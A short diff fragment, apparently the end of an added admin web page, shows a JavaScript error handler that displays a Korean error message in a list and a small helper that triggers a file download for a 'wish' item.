+    list.innerHTML='<div class="admin-empty">오류: '+e.message+'</div>';
+  }
+}
+
+function dlWish(url,id,ext){
+  const a=document.createElement('a');
+  a.href=url; a.download='wish_'+id+'.'+ext; a.click();
+}
+</script>
+</body>
+</html>
